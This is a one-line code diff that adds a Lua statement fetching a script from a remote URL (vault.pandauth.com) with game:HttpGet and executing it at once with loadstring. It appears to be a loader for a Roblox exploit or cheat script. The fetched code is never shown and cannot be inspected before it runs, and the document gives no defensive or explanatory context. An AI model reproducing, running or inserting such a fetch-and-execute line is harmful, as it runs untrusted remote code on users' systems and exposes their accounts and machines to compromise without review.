@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://vault.pandauth.com/vss/46e96d5f71cd1522"))()
